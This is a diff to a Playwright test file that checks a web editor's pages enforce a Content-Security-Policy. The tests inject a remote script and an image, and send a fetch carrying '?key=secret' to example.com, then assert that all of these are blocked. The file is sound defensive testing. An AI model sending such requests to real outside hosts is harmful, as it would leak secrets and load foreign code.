@@ -1,8 +1,17 @@
 import { readdir } from 'node:fs/promises'
 import { test, expect } from '@playwright/test'
+import { button, openMovie } from './studioHelpers'
 
-for (const path of ['./', './listening.html', './feedback.html'])
+for (const path of [
+  './',
+  './listening.html',
+  './feedback.html',
+  './voice/index.html',
+  './examples/index.html',
+])
   test(`${path} runs no foreign code and sends nothing to unknown servers`, async ({ page }) => {
+    // Not every host sends the header, so the page itself has to carry the rules.
+    expect(await (await page.request.get(path)).text()).toContain('http-equiv="Content-Security-Policy"')
     const reached: string[] = []
     await page.route('https://example.com/**', (route) => {
       reached.push(route.request().url())
@@ -18,7 +27,9 @@ for (const path of ['./', './listening.html', './feedback.html'])
       remote.src = 'https://example.com/x.js'
       const image = document.createElement('img')
       image.src = 'https://example.com/?key=secret'
-      document.body.append(inline, remote, image)
+      const style = document.createElement('style')
+      style.textContent = 'body { color: red }'
+      document.body.append(inline, remote, image, style)
       const sent = await fetch('https://example.com/?key=secret').then(
         () => true,
         () => false,
@@ -29,7 +40,7 @@ for (const path of ['./', './listening.html', './feedback.html'])
     expect(result).toEqual({
       sent: false,
       leaked: false,
-      blocked: ['connect-src', 'img-src', 'script-src-elem'],
+      blocked: ['connect-src', 'img-src', 'script-src-elem', 'style-src-elem'],
     })
     expect(reached).toEqual([])
   })
@@ -58,4 +69,33 @@ test('background tasks are held to the same rules', async ({ page }) => {
   )
   expect(sent).toBe(false)
   expect(reached).toBe(false)
+})
+
+test('the editor works within its own rules', async ({ page }) => {
+  await page.addInitScript(() => {
+    document.addEventListener('securitypolicyviolation', (e) => {
+      const blocked = JSON.parse(sessionStorage.blocked ?? '[]')
+      sessionStorage.blocked = JSON.stringify([...blocked, `${e.effectiveDirective} ${e.blockedURI}`])
+    })
+  })
+  await openMovie(page)
+  await page.locator('.words .token').first().click()
+  await page.keyboard.press('Backspace')
+  await button(page, 'Export').click()
+  await page.getByRole('checkbox', { name: /caption/i }).check()
+  await button(page, 'Export MP4').click()
+  await page.waitForEvent('download')
+  await page.reload()
+  await expect(page.locator('.words .token.deleted')).not.toHaveCount(0)
+  for (const path of [
+    './listening.html',
+    './feedback.html',
+    './voice/index.html',
+    './examples/index.html',
+  ]) {
+    await page.goto(path)
+    await page.getByRole('button', { name: '中文' }).first().click()
+    await expect(page.locator('html')).toHaveAttribute('lang', /^zh/)
+  }
+  expect(await page.evaluate(() => sessionStorage.blocked)).toBeUndefined()
 })
